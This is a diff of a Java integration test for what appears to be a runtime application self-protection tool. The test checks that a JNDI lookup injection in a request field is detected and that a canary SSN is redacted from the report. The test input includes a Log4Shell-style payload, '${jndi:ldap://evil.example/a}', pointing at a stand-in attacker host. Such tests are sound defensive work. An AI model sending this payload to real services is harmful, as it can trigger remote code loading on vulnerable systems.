@@ -141,12 +141,11 @@ final class SemanticHooksIntegrationTest {
       //    The finding is a request rule's, which reports on a copy of the request.
       lastDecryptedRequest.set("");
       probability.set(0.10d);
-      OhMyRaspHooks.enterHttpRequest(
+      OhMyRaspHooksRequestBodyTest.enterAndAsk(
           new OhMyRaspHooksRequestBodyTest.FormRequest(
               Map.of(
                   "private_ssn", new String[] {"SSN-CANARY-8821"},
-                  "q", new String[] {"${jndi:ldap://evil.example/a}"})),
-          null);
+                  "q", new String[] {"${jndi:ldap://evil.example/a}"})));
       String sentOnRequest = lastDecryptedRequest.get();
       assertTrue(sentOnRequest.contains("request_jndi_lookup"), sentOnRequest);
       assertFalse(sentOnRequest.contains("SSN-CANARY-8821"), sentOnRequest);
